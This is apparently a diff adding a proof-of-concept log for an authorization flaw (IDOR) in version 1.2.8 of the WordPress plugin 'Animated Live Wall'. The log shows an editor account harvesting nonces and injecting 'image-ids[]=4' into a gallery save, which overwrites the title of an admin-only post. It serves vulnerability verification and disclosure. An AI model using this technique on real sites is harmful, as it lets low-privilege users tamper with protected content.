@@ -1,0 +1,22 @@
+# Animated Live Wall 1.2.8 — IDOR verification transcript
+# Date: 2026-12-10T16:05:41Z  WP: 6.7.2  Plugin: 1.2.8
+# Attacker role: Editor (user 'editor1'). Target: secret_doc #4 (admin-only CPT).
+
+## Authorization boundary (WordPress core)
+  editor edit_post(secret) = DENIED
+  admin  edit_post(secret) = ALLOWED
+
+## BEFORE
+  secret #4 title = ORIGINAL SECRET TITLE
+
+## Exploit (HTTP, authenticated as editor1)
+  [+] Logged in as 'editor1' (editor).
+  [+] Harvested 57 form fields incl. real _wpnonce + alw_save_nonce.
+      _wpnonce      = 1f39428d7d
+      alw_save_nonce= 83c94913b7
+  [*] Submitting gallery save with injected image-ids[]=4 title='DEFACED-BY-EDITOR' ...
+  [+] Server responded HTTP 200. Save submitted.
+
+## AFTER
+  secret #4 title = DEFACED-BY-EDITOR
+  editor edit_post(secret) still = DENIED  (unchanged → change came via the plugin, not a granted cap)
